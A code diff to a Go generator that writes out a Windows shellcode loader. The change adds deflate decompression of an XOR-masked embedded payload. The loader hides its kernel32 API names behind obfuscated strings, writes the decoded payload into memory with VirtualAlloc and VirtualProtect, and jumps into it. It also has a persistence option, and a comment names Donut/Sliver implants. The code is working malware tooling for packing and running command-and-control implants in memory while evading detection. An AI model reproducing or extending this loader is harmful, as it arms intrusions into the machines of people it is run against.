@@ -38,7 +38,10 @@ func windowsSource(opts Options) string {
 	return `package main
 
 import (
+	"bytes"
+	"compress/flate"
 	_ "embed"
+	"io"
 	"os"
 	"os/exec"
 	"path/filepath"
@@ -57,6 +60,29 @@ var blob []byte
 var noise []byte
 
 var xorKey = []byte(` + strconv.Quote(combinedXORKey(opts)) + `)
+
+const (
+	defCompressed = ` + strconv.FormatBool(opts.compressed) + `
+	defRawLen     = ` + strconv.Itoa(opts.rawLen) + `
+)
+
+// payloadBytes returns the plaintext payload: XOR-mask off, then inflate when
+// the build embedded a deflated stream (raw deflate, tinfl-compatible).
+func payloadBytes() []byte {
+	out := make([]byte, len(blob))
+	copy(out, blob)
+	xor(out, xorKey)
+	if !defCompressed {
+		return out
+	}
+	r := flate.NewReader(bytes.NewReader(out))
+	defer r.Close()
+	plain, err := io.ReadAll(r)
+	if err != nil || len(plain) != defRawLen {
+		return nil
+	}
+	return plain
+}
 
 const (
 	persistMethod = ` + strconv.Quote(opts.Persistence) + `
@@ -222,11 +248,15 @@ func run() {
 	if len(blob) == 0 {
 		return
 	}
+	payload := payloadBytes()
+	if len(payload) == 0 {
+		return
+	}
 	k32 := syscall.NewLazyDLL(ds(` + q("kernel32.dll") + `))
 	va := k32.NewProc(ds(` + q("VirtualAlloc") + `))
 	vp := k32.NewProc(ds(` + q("VirtualProtect") + `))
 	flush := k32.NewProc(ds(` + q("FlushInstructionCache") + `))
-	n := uintptr(len(blob))
+	n := uintptr(len(payload))
 	page := uintptr(0x1000)
 	reg := (n + page - 1) &^ (page - 1)
 	if reg == 0 {
@@ -251,14 +281,13 @@ func run() {
 	}
 	dst := unsafe.Slice((*byte)(unsafe.Pointer(addr)), int(n))
 	const chunk = 0x1000
-	for off := 0; off < len(blob); off += chunk {
+	for off := 0; off < len(payload); off += chunk {
 		end := off + chunk
-		if end > len(blob) {
-			end = len(blob)
+		if end > len(payload) {
+			end = len(payload)
 		}
-		copy(dst[off:end], blob[off:end])
+		copy(dst[off:end], payload[off:end])
 	}
-	xor(dst, xorKey)
 	var old uint32
 	if r, _, _ := vp.Call(addr, n, rwx, uintptr(unsafe.Pointer(&old))); r == 0 {
 		return
@@ -274,7 +303,7 @@ func run() {
 	runtime.LockOSThread()
 	debug.SetGCPercent(-1)
 	jump(addr, stk)
-	runtime.KeepAlive(blob)
+	runtime.KeepAlive(payload)
 	runtime.KeepAlive(noise)
 	// Donut/Sliver PIC often starts the implant on another thread and
 	// returns. If this process exits, that thread dies with it. Lab builds
